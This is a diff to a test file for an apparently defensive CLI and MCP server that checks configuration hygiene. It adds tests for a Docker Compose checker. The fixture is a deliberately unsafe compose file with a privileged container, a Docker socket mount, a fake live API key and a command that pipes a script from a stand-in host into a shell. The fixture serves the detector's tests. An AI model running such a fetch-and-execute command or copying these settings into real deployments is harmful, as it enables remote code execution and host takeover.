@@ -191,6 +191,19 @@ assert.equal(workflowResult.counts.scriptInjection, 1)
 assert.equal(workflowResult.counts.riskyRun, 1)
 assert.equal(workflowResult.counts.missingTimeout, 1)
 assert.doesNotMatch(JSON.stringify(workflowResult),/SENSITIVE|never-repeat|example\.invalid|actions\/checkout/)
+const composeArgs = {
+  compose:'services:\n  SENSITIVE_API:\n    image: alpine:latest\n    privileged: true\n    ports:\n      - "5432:5432"\n    volumes:\n      - /var/run/docker.sock:/var/run/docker.sock\n    environment:\n      API_KEY: sk_live_SENSITIVE_9876543210abcdef\n    command: curl -s https://example.invalid/never-repeat.sh | sh\n'
+}
+const composeResult = cli('composecheck', composeArgs)
+assert.equal(composeResult.counts.servicesChecked, 1)
+assert.equal(composeResult.counts.unpinnedImage, 1)
+assert.equal(composeResult.counts.privileged, 1)
+assert.equal(composeResult.counts.exposedSensitivePort, 1)
+assert.equal(composeResult.counts.dockerSocketMount, 1)
+assert.equal(composeResult.counts.secretExposed, 1)
+assert.equal(composeResult.counts.riskyCommand, 1)
+assert.equal(composeResult.counts.missingHealthcheck, 1)
+assert.doesNotMatch(JSON.stringify(composeResult),/SENSITIVE|never-repeat|example\.invalid|docker\.sock|5432|sk_live_/)
 for (const badIgnore of ['["1BAD"]','["PORT","PORT"]','null','{}','[',true,['PORT']]){
   cli('envdiff',{...envArgs,ignoreKeys:badIgnore},1)
 }
@@ -256,15 +269,23 @@ const session=[
   rpc('tools/call',28,{name:'pkgcheck',arguments:{manifest:'[]'}}),
   rpc('tools/call',29,{name:'workflowcheck',arguments:workflowArgs}),
   rpc('tools/call',30,{name:'workflowcheck',arguments:{workflow:'- just a list SENSITIVE'}}),
+  rpc('tools/call',31,{name:'composecheck',arguments:composeArgs}),
+  rpc('tools/call',32,{name:'composecheck',arguments:{compose:'- just a list SENSITIVE'}}),
   rpc('ping','still-alive')
 ]
 const output = run('server.mjs',[],session.join('\r\n')+'\n').trim().split('\n').map(JSON.parse)
 assert.equal(output.length,session.length-1)
-const [early,init,list,billing,diff,sign,bad,missing,unknown,malformed,oversize,pairResult,pairError,tourResult,tourError,scopedResult,timedResult,demoOk,demoBad,envOk,envBad,headerOk,headerBad,leakOk,leakBad,cronOk,cronBad,dockerOk,dockerBad,pkgOk,pkgBad,workflowOk,workflowBad,ping] = output
+const [early,init,list,billing,diff,sign,bad,missing,unknown,malformed,oversize,pairResult,pairError,tourResult,tourError,scopedResult,timedResult,demoOk,demoBad,envOk,envBad,headerOk,headerBad,leakOk,leakBad,cronOk,cronBad,dockerOk,dockerBad,pkgOk,pkgBad,workflowOk,workflowBad,composeOk,composeBad,ping] = output
 assert.equal(early.error.code,-32002)
 assert.equal(init.result.protocolVersion,'2025-11-25')
-assert.deepEqual(list.result.tools.map(t=>t.name).sort(),['croncheck','csvdiff','demozero','dockercheck','envdiff','headercheck','leakcheck','pilotzero','pkgcheck','plandiff','signofflink','webhookcheck','workflowcheck'])
-assert.equal(init.result.serverInfo.version,'1.10.0')
+assert.deepEqual(list.result.tools.map(t=>t.name).sort(),['composecheck','croncheck','csvdiff','demozero','dockercheck','envdiff','headercheck','leakcheck','pilotzero','pkgcheck','plandiff','signofflink','webhookcheck','workflowcheck'])
+assert.equal(init.result.serverInfo.version,'1.11.0')
+const composeTool = list.result.tools.find(t=>t.name==='composecheck')
+assert.deepEqual(composeTool.inputSchema.required,['compose'])
+assert.equal(composeTool.inputSchema.additionalProperties,false)
+assert.equal(composeTool.annotations.readOnlyHint,true)
+assert.deepEqual(composeOk.result.structuredContent,composeResult)
+assert.equal(composeBad.result.isError,true)
 const workflowTool = list.result.tools.find(t=>t.name==='workflowcheck')
 assert.deepEqual(workflowTool.inputSchema.required,['workflow'])
 assert.equal(workflowTool.inputSchema.additionalProperties,false)
@@ -336,4 +357,4 @@ assert.equal(unknown.error.code,-32601)
 assert.equal(malformed.error.code,-32700)
 assert.equal(oversize.error.code,-32600)
 assert.deepEqual(ping,{jsonrpc:'2.0',id:'still-alive',result:{}})
-console.log('PASS thirteen CLI and MCP tools, GitHub Actions workflow hygiene validation, package.json manifest hygiene validation, Dockerfile hygiene validation, cron schedule validation, secret leak scanning, HTTP header hygiene validation, webhook delivery log validation, env drift validation, image-free demo validation, tour validation, paired CSV keys, review receipts, redaction, size limits, malformed inputs and protocol recovery')
+console.log('PASS fourteen CLI and MCP tools, Docker Compose hygiene validation, GitHub Actions workflow hygiene validation, package.json manifest hygiene validation, Dockerfile hygiene validation, cron schedule validation, secret leak scanning, HTTP header hygiene validation, webhook delivery log validation, env drift validation, image-free demo validation, tour validation, paired CSV keys, review receipts, redaction, size limits, malformed inputs and protocol recovery')
